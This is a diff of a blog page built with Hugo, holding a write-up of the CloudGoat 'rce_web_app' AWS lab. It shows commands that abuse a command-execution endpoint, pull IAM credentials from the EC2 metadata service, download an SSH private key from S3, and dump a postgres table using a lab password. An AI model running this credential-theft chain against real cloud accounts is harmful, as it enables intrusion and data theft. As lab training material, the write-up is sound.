@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -487,14 +487,14 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Find a secret stored in the RDS database.</p>
 <h3 id="solution">Solution</h3>
 <p>Start the scenario</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create rce_web_app
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create rce_web_app
 </span></span></code></pre></div>
 
 
 <details>
     <summary>Fix deployment errors</summary>
    <p>When deploying this scenario I got the following error:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Error: Your query returned no results. Please change your search criteria and try again.
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>Error: Your query returned no results. Please change your search criteria and try again.
 </span></span><span style="display:flex;"><span>│
 </span></span><span style="display:flex;"><span>│   with data.aws_ami.ubuntu,
 </span></span><span style="display:flex;"><span>│   on data_sources.tf line 4, in data <span style="color:#e6db74">&#34;aws_ami&#34;</span> <span style="color:#e6db74">&#34;ubuntu&#34;</span>:
@@ -502,45 +502,45 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>│
 </span></span></code></pre></div><p>If we look at cloudgoat&rsquo;s github page, we can see that there exists an issue which talks about this same error - <a href="https://github.com/RhinoSecurityLabs/cloudgoat/issues/362" target="_blank">https://github.com/RhinoSecurityLabs/cloudgoat/issues/362</a>.
 A <a href="https://github.com/RhinoSecurityLabs/cloudgoat/pull/365" target="_blank">fix</a> for this has been to update the ubuntu version and a couple of other changes but I wasn&rsquo;t able to just <code>pipx updgrade cloudgoat</code> to pull the latest version of all scenarios. I ended up doing the following steps to replace all scenario files direct from the latest commit.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>git clone https://github.com/RhinoSecurityLabs/cloudgoat.git
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>git clone https://github.com/RhinoSecurityLabs/cloudgoat.git
 </span></span><span style="display:flex;"><span>rm -rf /home/nsp/.local/pipx/venvs/cloudgoat/lib/python3.11/site-packages/cloudgoat/scenarios
 </span></span><span style="display:flex;"><span>cp -r cloudgoat/scenarios /home/nsp/.local/pipx/venvs/cloudgoat/lib/python3.11/site-packages/cloudgoat/
 </span></span></code></pre></div>
 </details>
 
-<p><img src="image.png" alt="got creds">
+<p><img src="/posts/cloud-security-8/image.png" alt="got creds">
 In this scenario, we have 2 paths to exploit - we can start as the IAM user Lara or the IAM user McDuck.</p>
 <h4 id="iam-user-lara">IAM User Lara</h4>
 <p>After setting up profile for lara user, we can try to enumerate any iam permissions but it seems like this user does not have any list permission on any iam resource. Trying to list out s3 buckets gives us some results</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># aws s3 ls --profile lara</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># aws s3 ls --profile lara</span>
 </span></span><span style="display:flex;"><span>2025-06-24 16:55:47 cg-keystore-s3-bucket-cgidxq4mbd0d1n
 </span></span><span style="display:flex;"><span>2025-06-24 16:55:48 cg-logs-s3-bucket-cgidxq4mbd0d1n
 </span></span><span style="display:flex;"><span>2025-06-24 16:55:48 cg-secret-s3-bucket-cgidxq4mbd0d1n
 </span></span><span style="display:flex;"><span>2025-05-28 16:16:16 elasticbeanstalk-us-east-1-1234567890
-</span></span></code></pre></div><p><img src="image-1.png" alt="s3 list lara">
+</span></span></code></pre></div><p><img src="/posts/cloud-security-8/image-1.png" alt="s3 list lara">
 We can see that we only have list permissions on one bucket <code>cg-logs-s3-bucket-cgidxq4mbd0d1n</code>. In this bucket, we can see 2 files
-<img src="image-2.png" alt="found 2 files"></p>
+<img src="/posts/cloud-security-8/image-2.png" alt="found 2 files"></p>
 <p>Using the following commands, we can copy them to our system.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 cp s3://cg-logs-s3-bucket-cgidxq4mbd0d1n/cg-lb-logs/AWSLogs/1234567890/elasticloadbalancing/us-east-1/2019/06/19/555555555555_elasticloadbalancing_us-east-1_app.cg-lb-cgidp347lhz47g.d36d4f13b73c2fe7_20190618T2140Z_10.10.10.100_5m9btchz.log . --profile lara
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 cp s3://cg-logs-s3-bucket-cgidxq4mbd0d1n/cg-lb-logs/AWSLogs/1234567890/elasticloadbalancing/us-east-1/2019/06/19/555555555555_elasticloadbalancing_us-east-1_app.cg-lb-cgidp347lhz47g.d36d4f13b73c2fe7_20190618T2140Z_10.10.10.100_5m9btchz.log . --profile lara
 </span></span><span style="display:flex;"><span>aws s3 cp s3://cg-logs-s3-bucket-cgidxq4mbd0d1n/cg-lb-logs/AWSLogs/1234567890/ELBAccessLogTestFile . --profile lara
-</span></span></code></pre></div><p><img src="image-3.png" alt="log files">
+</span></span></code></pre></div><p><img src="/posts/cloud-security-8/image-3.png" alt="log files">
 From the log files, we can get a URL - <a href="http://cg-lb-cgidxq4mbd0d1n-500781792.us-east-1.elb.amazonaws.com:80/mkja1xijqf0abo1h9glg.html" target="_blank">http://cg-lb-cgidxq4mbd0d1n-500781792.us-east-1.elb.amazonaws.com:80/mkja1xijqf0abo1h9glg.html</a> which seems to be that of an elastic load balancer and the special endpoint <code>/mkja1xijqf0abo1h9glg.html</code> gives us access to run commands.</p>
-<p><img src="image-4.png" alt="command execution">
+<p><img src="/posts/cloud-security-8/image-4.png" alt="command execution">
 Using command execution we can exploit the <a href="https://hackingthe.cloud/aws/general-knowledge/intro_metadata_service/" target="_blank">metadata service</a> to get credentials.
-<img src="image-5.png" alt="curl metadata"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl http://169.254.169.254/latest/meta-data/iam/security-credentials/cg-ec2-role-cgidxq4mbd0d1n
+<img src="/posts/cloud-security-8/image-5.png" alt="curl metadata"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl http://169.254.169.254/latest/meta-data/iam/security-credentials/cg-ec2-role-cgidxq4mbd0d1n
 </span></span></code></pre></div><p>Once we set-up the new credentials we can see that we have now assumed a different role</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># aws sts get-caller-identity --profile laradone</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># aws sts get-caller-identity --profile laradone</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserId&#34;</span>: <span style="color:#e6db74">&#34;AROASA4MJEJAL2HOWZYOZ:i-09db21655fdec5238&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;Account&#34;</span>: <span style="color:#e6db74">&#34;1234567890&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;Arn&#34;</span>: <span style="color:#e6db74">&#34;arn:aws:sts::1234567890:assumed-role/cg-ec2-role-cgidxq4mbd0d1n/i-09db21655fdec5238&#34;</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>Using this role, we are able to access another s3 bucket which we found earlier but did not have access to - <code>cg-secret-s3-bucket-cgidxq4mbd0d1n</code>. In this bucket there is a db.txt file which contains a username and a passsword.
-<img src="image-6.png" alt="found password">
+<img src="/posts/cloud-security-8/image-6.png" alt="found password">
 Since our goal is to find the secret in the RDS database, we can try listing the available RDS databases.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws rds describe-db-instances --profile laradone --region us-east-1
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws rds describe-db-instances --profile laradone --region us-east-1
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;DBInstances&#34;</span>: [
 </span></span><span style="display:flex;"><span>        {
 </span></span><span style="display:flex;"><span>            <span style="color:#f92672">&#34;DBInstanceIdentifier&#34;</span>: <span style="color:#e6db74">&#34;cg-rds-instance-cgidxq4mbd0d1n&#34;</span>,
@@ -650,18 +650,18 @@ Since our goal is to find the secret in the RDS database, we can try listing the
 </span></span><span style="display:flex;"><span>    ]
 </span></span><span style="display:flex;"><span>}
 </span></span></code></pre></div><p>This gives us the address and the port using which we can connect to the postgresql database. The database is not exposed to the public so at this point we either need to get a reverse shell or execute psql commands from within the webshell itself.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># list tables</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># list tables</span>
 </span></span><span style="display:flex;"><span>psql postgresql://cgadmin:Purplepwny2029@cg-rds-instance-cgidxq4mbd0d1n.ca94m8eqyhd5.us-east-1.rds.amazonaws.com:5432/cloudgoat -c <span style="color:#e6db74">&#39;\dt&#39;</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># get data from table</span>
 </span></span><span style="display:flex;"><span>psql postgresql://cgadmin:Purplepwny2029@cg-rds-instance-cgidxq4mbd0d1n.ca94m8eqyhd5.us-east-1.rds.amazonaws.com:5432/cloudgoat -c <span style="color:#e6db74">&#39;select * from sensitive_information;&#39;</span>
-</span></span></code></pre></div><p><img src="image-7.png" alt="got flag"></p>
+</span></span></code></pre></div><p><img src="/posts/cloud-security-8/image-7.png" alt="got flag"></p>
 <hr>
 <h4 id="iam-user-mcduck">IAM User McDuck</h4>
 <p>This use has ListBucket permission only on the bucket <code>cg-keystore-s3-bucket-cgidxq4mbd0d1n</code> which contains a public key and a private key. Using the following command, we can download both the files.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 sync s3://cg-keystore-s3-bucket-cgidxq4mbd0d1n . --profile mcduck
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws s3 sync s3://cg-keystore-s3-bucket-cgidxq4mbd0d1n . --profile mcduck
 </span></span></code></pre></div><p>This private key may be useful for us to connect to any EC2 instances that are using this key pair. We can list the EC2 instances.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws ec2 describe-instances --profile mcduck --region us-east-1
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>{
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#75715e">// aws ec2 describe-instances --profile mcduck --region us-east-1
+</span></span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#960050;background-color:#1e0010">...</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;NetworkInterfaces&#34;</span>: [
 </span></span><span style="display:flex;"><span>        {
@@ -672,20 +672,21 @@ Since our goal is to find the secret in the RDS database, we can try listing the
 </span></span><span style="display:flex;"><span>            },
 </span></span><span style="display:flex;"><span>    <span style="color:#960050;background-color:#1e0010">...</span>
 </span></span></code></pre></div><p>This gives us an ip address and using the private key we got earlier, we are able to ssh into the EC2 instance.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">700</span> cloudgoat
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">700</span> cloudgoat
 </span></span><span style="display:flex;"><span>ssh -i cloudgoat ubuntu@52.70.25.168
 </span></span></code></pre></div><p>From here, we can run the same curl command to get credentials from the metadata service.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl http://169.254.169.254/latest/meta-data/iam/security-credentials/cg-ec2-role-cgidxq4mbd0d1n
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl http://169.254.169.254/latest/meta-data/iam/security-credentials/cg-ec2-role-cgidxq4mbd0d1n
 </span></span></code></pre></div><p>With this credentials we can find the same db.txt in an s3 bucket and then find out the rds endpoint url using which we connect to the postgresql database and get the flag.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># list tables</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># list tables</span>
 </span></span><span style="display:flex;"><span>psql postgresql://cgadmin:Purplepwny2029@cg-rds-instance-cgidxq4mbd0d1n.ca94m8eqyhd5.us-east-1.rds.amazonaws.com:5432/cloudgoat -c <span style="color:#e6db74">&#39;\dt&#39;</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># get data from table</span>
 </span></span><span style="display:flex;"><span>psql postgresql://cgadmin:Purplepwny2029@cg-rds-instance-cgidxq4mbd0d1n.ca94m8eqyhd5.us-east-1.rds.amazonaws.com:5432/cloudgoat -c <span style="color:#e6db74">&#39;select * from sensitive_information;&#39;</span>
-</span></span></code></pre></div><p><img src="image-8.png" alt="got flag again"></p>
+</span></span></code></pre></div><p><img src="/posts/cloud-security-8/image-8.png" alt="got flag again"></p>
 <blockquote>
-<p>Flag = V!C70RY-4hy2809gnbv40h8g4b</p></blockquote>
+<p>Flag = V!C70RY-4hy2809gnbv40h8g4b</p>
+</blockquote>
 <p>Stop the scenario</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy rce_web_app
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy rce_web_app
 </span></span></code></pre></div>
   
   
